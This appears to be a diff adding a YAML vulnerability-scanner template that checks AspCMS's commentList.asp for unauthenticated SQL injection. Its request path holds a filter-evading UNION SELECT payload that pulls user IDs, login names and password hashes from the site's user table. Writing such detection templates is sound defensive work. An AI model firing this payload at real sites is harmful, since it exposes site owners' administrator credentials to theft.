@@ -1,0 +1,20 @@
+id: aspcms-commentlist-sqli
+info:
+  name: AspCMS commentList.asp - SQL Injection
+  severity: high
+  tags:
+  - aspcms
+  - sqli
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/plug/comment/commentList.asp?id=-1%20unmasterion%20semasterlect%20top%201%20UserID,GroupID,LoginName,Password,now(),null,1%20%20frmasterom%20{prefix}user'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code_1 == 200
+    - contains(body,'clistbox') && contains(body,'UserID,GroupID,LoginName,Password')
+    condition: and
